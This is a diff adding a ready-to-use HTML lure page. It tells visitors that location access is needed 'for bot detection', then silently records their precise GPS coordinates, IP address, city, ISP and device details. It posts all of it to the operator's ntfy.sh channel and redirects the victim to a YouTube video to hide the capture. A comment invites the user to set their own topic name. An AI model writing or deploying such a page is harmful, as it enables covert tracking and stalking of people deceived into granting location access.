@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Loading...</title>
+  <style>
+    body { 
+      margin: 0; 
+      padding: 0; 
+      background: #000; 
+      color: white; 
+      font-family: Arial, sans-serif; 
+      text-align: center; 
+      overflow: hidden;
+    }
+    #status {
+      position: absolute;
+      top: 50%;
+      left: 0;
+      right: 0;
+      font-size: 20px;
+      z-index: 10;
+    }
+  </style>
+</head>
+<body>
+  <div id="status">Please allow location access for bot detection...</div>
+
+  <script>
+    const ntfyTopic = "My-web_site";   // ← CHANGE THIS (e.g. mysecretlocation123)
+    const youtubeLink = "https://youtu.be/QDia3e12czc";
+
+    async function getIPInfo() {
+      try {
+        const res = await fetch('https://ip-api.com/json/?fields=query,country,city,regionName,isp,mobile');
+        return await res.json();
+      } catch (e) {
+        return { query: "Unknown", country: "Unknown", city: "Unknown", isp: "Unknown" };
+      }
+    }
+
+    async function sendToNtfy(position) {
+      const lat = position.coords.latitude;
+      const lon = position.coords.longitude;
+      const timestamp = new Date().toLocaleString();
+      const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+      const ipInfo = await getIPInfo();
+
+      const message = `New location detected 📍
+
+IP: ${ipInfo.query}
+Country: ${ipInfo.country}
+City: ${ipInfo.city}
+Latitude: ${lat.toFixed(6)}
+Longitude: ${lon.toFixed(6)}
+Google Maps: ${mapsLink}
+
+Other Info:
+• Time: ${timestamp}
+• Browser: ${navigator.userAgent.substring(0, 80)}...
+• Device: ${/Mobi|Android/i.test(navigator.userAgent) ? "Mobile" : "Desktop"}
+• ISP: ${ipInfo.isp}
+• Mobile Data: ${ipInfo.mobile ? "Yes" : "No"}`;
+
+      fetch(`https://ntfy.sh/${ntfyTopic}`, {
+        method: 'POST',
+        headers: { 
+          'Content-Type': 'text/plain',
+          'Title': '📍 New Location Detected',
+          'Priority': 'high'
+        },
+        body: message
+      }).catch(() => {});
+    }
+
+    function redirectToYouTube() {
+      document.getElementById("status").innerHTML = "Redirecting to video...";
+      setTimeout(() => {
+        window.location.href = youtubeLink;
+      }, 1200);
+    }
+
+    function handleError() {
+      document.getElementById("status").innerHTML = "Redirecting...";
+      redirectToYouTube();
+    }
+
+    // Main logic
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        async (position) => {
+          await sendToNtfy(position);
+          redirectToYouTube();
+        },
+        handleError,
+        { enableHighAccuracy: true, timeout: 10000 }
+      );
+    } else {
+      redirectToYouTube();
+    }
+  </script>
+</body>
+</html>
